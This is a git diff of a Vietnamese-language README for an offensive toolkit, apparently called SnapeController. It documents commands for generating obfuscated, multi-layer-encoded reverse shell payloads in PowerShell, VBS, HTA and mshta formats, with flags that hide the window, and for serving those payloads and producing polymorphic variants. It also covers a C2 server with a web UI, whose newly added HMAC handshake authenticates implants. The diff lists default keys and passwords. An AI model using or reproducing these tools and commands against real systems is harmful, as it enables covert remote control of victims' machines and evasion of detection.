@@ -13,7 +13,7 @@ SnapeController/
 
 ## snape_shell.py — Payload Generator
 
-Tạo reverse shell payload với obfuscation và multi-layer base64 encoding.
+Tạo reverse shell payload với obfuscation, multi-layer base64 encoding và HMAC challenge-response handshake.
 
 ### Cú pháp
 
@@ -44,6 +44,7 @@ python snape_shell.py revshell -i <IP> -p <PORT> [options]
 | `-f`, `--format` | `powershell` | Format output: `powershell` `cmd` `hta` `vbs` `mshta` |
 | `-o`, `--obf-profile` | `aggressive` | Mức obfuscation: `minimal` `aggressive` `random` |
 | `-l`, `--layers` | `1` | Số lớp encoding: `1` `2` `3` |
+| `--key` | `snapec2_secret` | HMAC shared key (phải khớp với `--key` trên server) |
 | `--enc-b64` | tắt | Giấu IP/port trong base64 bên trong payload |
 | `--keep-pwd` | tắt | Hiện thư mục hiện tại trong prompt (`PS $(pwd)>`) |
 | `--do-not-hide` | tắt | Bỏ các flag `-NoP -sta -NonI -W Hidden` |
@@ -55,14 +56,14 @@ python snape_shell.py revshell -i <IP> -p <PORT> [options]
 # Payload cơ bản
 python snape_shell.py revshell -i 192.168.1.10 -p 4444
 
-# Format VBS (ẩn hoàn toàn khỏi taskbar)
-python snape_shell.py revshell -i 192.168.1.10 -p 4444 -f vbs
+# Custom key (phải khớp với C2 --key)
+python snape_shell.py revshell -i 192.168.1.10 -p 4444 --key "my_secret"
 
-# 3 lớp encoding + giấu IP trong base64
-python snape_shell.py revshell -i 192.168.1.10 -p 4444 -l 3 --enc-b64
+# Format VBS + 3 lớp encoding
+python snape_shell.py revshell -i 192.168.1.10 -p 4444 -f vbs -l 3
 
-# Obfuscation random + verbose để xem payload trước khi encode
-python snape_shell.py revshell -i 192.168.1.10 -p 4444 -o random -v
+# Giấu IP/port trong base64
+python snape_shell.py revshell -i 192.168.1.10 -p 4444 --enc-b64
 ```
 
 ---
@@ -83,16 +84,14 @@ python snape_shell.py server -i <IP> -p <PORT> [options]
 | `-o`, `--outfile` | random | Tên file payload (random nếu bỏ qua) |
 | `--keep-file` | tắt | Giữ file payload sau khi serve xong |
 | `-f`, `--format` | `powershell` | Format output |
-| `-o`, `--obf-profile` | `aggressive` | Mức obfuscation |
+| `--obf-profile` | `aggressive` | Mức obfuscation |
 | `-l`, `--layers` | `1` | Số lớp encoding |
+| `--key` | `snapec2_secret` | HMAC shared key |
 
 **Ví dụ:**
 
 ```bash
-# Host payload, serve trên port 8000
 python snape_shell.py server -i 192.168.1.10 -p 4444
-
-# Đặt tên file cụ thể, serve trên port 9090
 python snape_shell.py server -i 192.168.1.10 -p 4444 --server-port 9090 -o update.ps1
 ```
 
@@ -118,12 +117,12 @@ python snape_shell.py polymorph -i <IP> -p <PORT> [options]
 | `-p`, `--port` | *(bắt buộc)* | Port reverse shell |
 | `-n`, `--count` | `3` | Số biến thể cần tạo |
 | `-l`, `--layers` | `1` | Số lớp encoding |
+| `--key` | `snapec2_secret` | HMAC shared key |
 | `--enc-b64` | tắt | Giấu IP/port trong base64 |
 
 **Ví dụ:**
 
 ```bash
-# Tạo 5 biến thể, 2 lớp encoding
 python snape_shell.py polymorph -i 192.168.1.10 -p 4444 -n 5 -l 2
 ```
 
@@ -131,7 +130,7 @@ python snape_shell.py polymorph -i 192.168.1.10 -p 4444 -n 5 -l 2
 
 ## snapec2.py — C2 Server
 
-Nhận kết nối từ target, quản lý session qua CLI hoặc Web UI.
+Nhận kết nối từ target, xác thực implant qua HMAC challenge-response, quản lý session qua CLI hoặc Web UI.
 
 ### Cú pháp
 
@@ -145,25 +144,43 @@ python snapec2.py [options]
 | `--port` | `4444` | Port lắng nghe reverse shell |
 | `--web-port` | `8080` | Port Web UI |
 | `--password` | `snapec2` | Mật khẩu đăng nhập Web UI |
+| `--key` | `snapec2_secret` | HMAC shared key (phải khớp với payload `--key`) |
+| `--no-auth` | tắt | Tắt challenge-response (dùng với msfvenom / legacy shell) |
 | `--no-cli` | tắt | Tắt CLI, chỉ dùng Web UI |
 | `--no-banner` | tắt | Bỏ banner khi khởi động |
 
 **Ví dụ:**
 
 ```bash
-# Khởi động với cấu hình mặc định
+# Mặc định (có auth)
 python snapec2.py
+
+# Custom key — phải khớp với snape_shell.py --key
+python snapec2.py --key "my_secret"
+
+# Tắt auth — dùng với msfvenom hoặc SnapeReverseTCP
+python snapec2.py --no-auth
 
 # Đổi port và password
 python snapec2.py --port 9001 --web-port 8443 --password mypassword
-
-# Chạy nền, không cần CLI
-python snapec2.py --no-cli --no-banner
 ```
+
+### Challenge-Response Auth
+
+Khi `--no-auth` không được bật, mỗi implant kết nối vào phải hoàn thành handshake:
+
+```
+Server → CHALLENGE:<nonce>:<timestamp>
+Client → RESPONSE:<HMAC-SHA256(key, nonce+timestamp)>
+```
+
+Implant không đúng key hoặc không có handshake bị disconnect ngay, không vào session list.
+
+Payload tạo bởi `snape_shell.py` có sẵn handshake. Msfvenom / shell tay cần `--no-auth`.
 
 ### Web UI
 
-Truy cập `http://<IP>:<web-port>` trên trình duyệt, đăng nhập bằng password đã cấu hình.
+Truy cập `http://<IP>:<web-port>`, đăng nhập bằng password đã cấu hình.
 
 Tính năng:
 - Xem danh sách session (alive / dead)
@@ -182,6 +199,3 @@ Tính năng:
 | `prune` | Xóa các session đã chết |
 | `clear` | Xóa màn hình |
 | `exit` | Tắt server |
-
----
-
